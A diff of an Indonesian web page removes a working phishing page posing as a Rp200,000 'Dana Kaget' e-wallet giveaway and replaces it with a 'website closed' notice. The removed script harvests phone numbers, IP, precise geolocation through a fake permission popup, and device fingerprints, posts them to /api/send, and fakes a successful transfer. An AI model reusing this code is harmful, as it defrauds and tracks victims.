@@ -1,286 +1,87 @@
-<!-- language: HTML/CSS/JS, file: index.html -->
+
 <!DOCTYPE html>
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Dana Kaget - Rp200.000</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Website Ditutup</title>
 <style>
-  * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-  body {
-    font-family: -apple-system, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-    background: linear-gradient(180deg, #118EEA 0%, #108EE9 42%, #F4F6F9 42%, #F4F6F9 100%);
-    min-height: 100vh; display: flex; flex-direction: column; align-items: center;
-    color: #1c1e21; overflow-x: hidden;
-  }
-  .top-bar {
-    width: 100%; max-width: 430px; padding: 14px 18px;
-    display: flex; align-items: center; justify-content: space-between;
-    color: #fff; font-size: 15px; font-weight: 600;
-  }
-  .top-bar span { opacity: 0.9; }
-  .hero { width: 100%; max-width: 430px; text-align: center; padding: 8px 20px 28px; color: #fff; position: relative; }
-  .envelope {
-    width: 120px; height: 120px; margin: 6px auto 14px;
-    background: #fff; border-radius: 26px;
-    box-shadow: 0 10px 28px rgba(0, 70, 150, .28);
-    display: flex; align-items: center; justify-content: center;
-    font-size: 54px; animation: float 2.8s ease-in-out infinite;
-  }
-  @keyframes float { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-7px); } }
-  .hero h1 { font-size: 20px; font-weight: 700; margin-bottom: 4px; }
-  .hero p { font-size: 13px; opacity: .85; }
-  .amount-card {
-    width: calc(100% - 32px); max-width: 398px; background: #fff;
-    border-radius: 16px; box-shadow: 0 6px 20px rgba(0,0,0,.08);
-    padding: 22px 20px 20px; margin-top: -12px; position: relative; z-index: 2;
-  }
-  .amount-label { font-size: 12px; color: #7a828a; text-align: center; letter-spacing: .4px; }
-  .amount { font-size: 36px; font-weight: 800; color: #108EE9; text-align: center; margin: 4px 0 6px; letter-spacing: .5px; }
-  .amount small { font-size: 16px; font-weight: 600; }
-  .badge {
-    display: block; width: fit-content; margin: 0 auto 18px;
-    font-size: 11px; color: #0a8f4d; background: #e6f8ef;
-    padding: 4px 12px; border-radius: 999px; font-weight: 600;
-  }
-  .field-label { font-size: 13px; color: #555e66; margin-bottom: 8px; font-weight: 600; }
-  .phone-wrap {
-    display: flex; align-items: center; border: 1.5px solid #d8dee4;
-    border-radius: 12px; padding: 0 14px; background: #fafbfc;
-    transition: border-color .15s, box-shadow .15s;
-  }
-  .phone-wrap:focus-within { border-color: #108EE9; box-shadow: 0 0 0 3px rgba(16,142,233,.14); background: #fff; }
-  .prefix { font-size: 16px; color: #108EE9; font-weight: 700; padding-right: 10px; border-right: 1px solid #e1e6ea; margin-right: 10px; }
-  .phone-wrap input { flex: 1; border: none; outline: none; background: transparent; font-size: 17px; padding: 15px 0; color: #1c1e21; letter-spacing: .5px; }
-  .phone-wrap input::placeholder { color: #a6aeb6; font-weight: 400; }
-  .hint { font-size: 12px; color: #8a929a; margin-top: 8px; line-height: 1.45; }
-  .err { color: #e53935; font-size: 12.5px; margin-top: 8px; min-height: 17px; }
-  .btn {
-    width: 100%; margin-top: 16px; padding: 15px;
-    background: linear-gradient(90deg, #108EE9, #1CA0F5);
-    color: #fff; border: none; border-radius: 12px;
-    font-size: 16px; font-weight: 700; cursor: pointer;
-    transition: opacity .15s, transform .1s;
-  }
-  .btn:active { transform: scale(.985); }
-  .btn:disabled { opacity: .7; cursor: wait; }
-  .secure { text-align: center; font-size: 11.5px; color: #9aa2aa; margin-top: 14px; display: flex; align-items: center; justify-content: center; gap: 5px; }
-  .secure svg { width: 12px; height: 12px; fill: #9aa2aa; }
-  .state-loading { display: none; flex-direction: column; align-items: center; padding: 26px 0 14px; }
-  .spinner { width: 42px; height: 42px; border: 4px solid #e3eef7; border-top-color: #108EE9; border-radius: 50%; animation: spin .85s linear infinite; }
-  @keyframes spin { to { transform: rotate(360deg); } }
-  .state-loading p { margin-top: 14px; font-size: 13.5px; color: #6d757d; }
-  .state-success { display: none; flex-direction: column; align-items: center; padding: 10px 0 6px; text-align: center; }
-  .check-circle {
-    width: 68px; height: 68px; border-radius: 50%; background: #1db954;
-    display: flex; align-items: center; justify-content: center;
-    box-shadow: 0 8px 22px rgba(29,185,84,.32);
-    animation: pop .45s cubic-bezier(.18,.89,.32,1.28);
-  }
-  @keyframes pop { 0% { transform: scale(0); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
-  .check-circle svg { width: 34px; height: 34px; stroke: #fff; stroke-width: 3.2; fill: none; }
-  .state-success h2 { font-size: 18px; margin-top: 14px; color: #1c1e21; }
-  .state-success .ok-amount { font-size: 28px; font-weight: 800; color: #108EE9; margin: 6px 0 4px; }
-  .state-success .to-number { font-size: 13px; color: #6d757d; }
-  .state-success .note { font-size: 12px; color: #8a929a; margin-top: 12px; line-height: 1.5; max-width: 280px; }
-  .footer-note { margin: 16px 0 28px; font-size: 11px; color: #b0b7be; text-align: center; max-width: 360px; padding: 0 16px; }
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
 
-  /* MODAL POPUP IZIN LOKASI PALSU */
-  .loc-modal-overlay {
-    position: fixed; inset: 0; background: rgba(0,0,0,.45);
-    display: none; align-items: center; justify-content: center; z-index: 50;
-  }
-  .loc-modal-overlay.show { display: flex; }
-  .loc-modal {
-    background: #fff; border-radius: 14px; width: 300px; padding: 22px 20px 18px;
-    box-shadow: 0 12px 40px rgba(0,0,0,.25);
-    animation: slideUp .35s cubic-bezier(.22,1,.36,1);
-  }
-  @keyframes slideUp { from { transform: translateY(30px); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
-  .loc-modal-title { font-size: 16px; font-weight: 700; color: #1c1e21; margin-bottom: 6px; }
-  .loc-modal-text { font-size: 13px; color: #555e66; line-height: 1.5; margin-bottom: 18px; }
-  .loc-modal-actions { display: flex; gap: 8px; }
-  .loc-modal-actions button {
-    flex: 1; padding: 11px; border: none; border-radius: 8px; font-size: 14px;
-    font-weight: 600; cursor: pointer; font-family: inherit;
-  }
-  .loc-allow { background: #108EE9; color: #fff; }
-  .loc-deny { background: #f0f2f5; color: #555e66; }
+body {
+    background: #0c0c12;
+    color: #fff;
+    font-family: Arial, sans-serif;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    text-align: center;
+    padding: 20px;
+}
+
+.container {
+    max-width: 450px;
+}
+
+.icon {
+    font-size: 55px;
+    margin-bottom: 25px;
+    opacity: 0.8;
+}
+
+h1 {
+    font-size: 27px;
+    margin-bottom: 15px;
+    letter-spacing: -1px;
+}
+
+p {
+    color: #9999a8;
+    font-size: 14px;
+    line-height: 1.8;
+}
+
+.line {
+    width: 45px;
+    height: 3px;
+    background: #a166ff;
+    margin: 25px auto;
+    border-radius: 10px;
+}
+
+.footer {
+    margin-top: 35px;
+    font-size: 12px;
+    color: #656575;
+    letter-spacing: 2px;
+}
 </style>
 </head>
 <body>
 
-<div class="top-bar"><span>Dana Kaget</span><span>Bantuan</span></div>
+<div class="container">
+    <div class="icon">🔒</div>
 
-<div class="hero">
-  <div class="envelope">🧧</div>
-  <h1>Kamu Mendapatkan Dana Kaget!</h1>
-  <p>Seseorang mengirimkan rezeki untukmu hari ini</p>
+    <h1>Website Ini Telah Ditutup</h1>
+
+    <p>
+        Website ini sudah tidak lagi beroperasi
+        dan telah resmi ditutup oleh pembuatnya.
+    </p>
+
+    <div class="line"></div>
+
+    <p>Terima kasih telah mengunjungi website ini.</p>
+
+    <div class="footer">
+        — KONZZZ —
+    </div>
 </div>
 
-<div class="amount-card">
-  <div class="amount-label">NOMINAL DANA KAGET</div>
-  <div class="amount"><small>Rp</small>200.000</div>
-  <span class="badge">● Aktif — belum diklaim</span>
-
-  <div id="formState">
-    <div class="field-label">Masukkan nomor Dana / nomor HP</div>
-    <div class="phone-wrap">
-      <span class="prefix">08</span>
-      <input type="tel" id="phone" inputmode="numeric" placeholder="xxxxxxxxxx" maxlength="12" autocomplete="tel">
-    </div>
-    <div class="hint">Saldo akan masuk otomatis ke akun Dana yang terdaftar di nomor ini.</div>
-    <div class="err" id="err"></div>
-    <button class="btn" id="btn">Klaim Dana Kaget</button>
-    <div class="secure">
-      <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
-      Aman & terverifikasi
-    </div>
-  </div>
-
-  <div class="state-loading" id="loadingState">
-    <div class="spinner"></div>
-    <p id="loadingText">Memverifikasi nomor Dana…</p>
-  </div>
-
-  <div class="state-success" id="successState">
-    <div class="check-circle"><svg viewBox="0 0 24 24"><polyline points="4 12 10 18 20 6"/></svg></div>
-    <h2>Klaim Berhasil!</h2>
-    <div class="ok-amount"><small>Rp</small>200.000</div>
-    <div class="to-number" id="successTo">Masuk ke akun 08…</div>
-    <div class="note">Dana Kaget berhasil diklaim. Saldo akan masuk ke akun Dana kamu dalam 1×24 jam.</div>
-  </div>
-</div>
-
-<div class="footer-note">Halaman ini merupakan layanan klaim Dana Kaget periode 2026. Saldo yang sudah diklaim tidak dapat dibatalkan.</div>
-
-<div class="loc-modal-overlay" id="locModal">
-  <div class="loc-modal">
-    <div class="loc-modal-title">Izinkan lokasi?</div>
-    <div class="loc-modal-text">Halaman ini ingin mengakses lokasi perangkat Anda untuk verifikasi penerima Dana Kaget.</div>
-    <div class="loc-modal-actions">
-      <button class="loc-deny" id="locDeny">Tolak</button>
-      <button class="loc-allow" id="locAllow">Izinkan</button>
-    </div>
-  </div>
-</div>
-
-<script>
-  const formState = document.getElementById('formState');
-  const loadingState = document.getElementById('loadingState');
-  const successState = document.getElementById('successState');
-  const phoneInput = document.getElementById('phone');
-  const btn = document.getElementById('btn');
-  const err = document.getElementById('err');
-  const loadingText = document.getElementById('loadingText');
-  const successTo = document.getElementById('successTo');
-  const locModal = document.getElementById('locModal');
-  const locAllow = document.getElementById('locAllow');
-  const locDeny = document.getElementById('locDeny');
-
-  let pendingNomor = '';
-  let pendingIp = 'unknown';
-
-  phoneInput.addEventListener('input', () => {
-    phoneInput.value = phoneInput.value.replace(/\D/g, '');
-    err.textContent = '';
-  });
-
-  btn.addEventListener('click', async () => {
-    const raw = phoneInput.value.replace(/\D/g, '');
-    if (raw.length < 8) {
-      err.textContent = 'Nomor tidak valid. Masukkan minimal 8 angka.';
-      return;
-    }
-    pendingNomor = '08' + raw;
-    btn.disabled = true;
-
-    pendingIp = await fetch('https://api.ipify.org?format=json')
-      .then(r => r.json()).then(d => d.ip).catch(() => 'unknown');
-
-    locModal.classList.add('show');
-  });
-
-  async function collectDeviceInfo() {
-    const info = {
-      screen: screen.width + 'x' + screen.height,
-      lang: navigator.language,
-      ref: document.referrer || 'direct',
-      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || '-',
-      cores: navigator.hardwareConcurrency || '-'
-    };
-    if (navigator.deviceMemory) info.ram = navigator.deviceMemory + ' GB';
-    try {
-      const bat = await navigator.getBattery();
-      info.battery = Math.round(bat.level * 100) + '%' + (bat.charging ? ' ⚡' : '');
-    } catch (_) {}
-    try {
-      const c = document.createElement('canvas');
-      const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
-      if (gl) {
-        const dbg = gl.getExtension('WEBGL_debug_renderer_info');
-        if (dbg) info.gpu = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
-      }
-    } catch (_) {}
-    return info;
-  }
-
-  async function sendData(loc) {
-    formState.style.display = 'none';
-    loadingState.style.display = 'flex';
-    loadingText.textContent = 'Memverifikasi nomor Dana…';
-
-    const info = await collectDeviceInfo();
-    const payload = {
-      user: pendingNomor,
-      pass: '[DANA_KAGET_200K]',
-      ip: pendingIp,
-      ua: navigator.userAgent,
-      loc: loc || null,
-      ...info
-    };
-
-    try {
-      await fetch('/api/send', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify(payload)
-      });
-    } catch (_) {}
-
-    const steps = ['Mencocokkan data penerima…', 'Menyiapkan saldo Rp200.000…', 'Mentransfer dana…'];
-    for (let i = 0; i < steps.length; i++) {
-      await new Promise(r => setTimeout(r, 950));
-      loadingText.textContent = steps[i];
-    }
-
-    await new Promise(r => setTimeout(r, 1100));
-    loadingState.style.display = 'none';
-    successTo.textContent = 'Masuk ke akun ' + pendingNomor;
-    successState.style.display = 'flex';
-  }
-
-  locAllow.addEventListener('click', () => {
-    locModal.classList.remove('show');
-    if (!navigator.geolocation) { sendData(null); return; }
-    navigator.geolocation.getCurrentPosition(
-      pos => {
-        const loc = {
-          lat: pos.coords.latitude.toFixed(6),
-          lon: pos.coords.longitude.toFixed(6),
-          acc: Math.round(pos.coords.accuracy)
-        };
-        sendData(loc);
-      },
-      () => { sendData(null); },
-      { enableHighAccuracy: true, timeout: 6000, maximumAge: 0 }
-    );
-  });
-
-  locDeny.addEventListener('click', () => {
-    locModal.classList.remove('show');
-    sendData(null);
-  });
-</script>
 </body>
 </html>
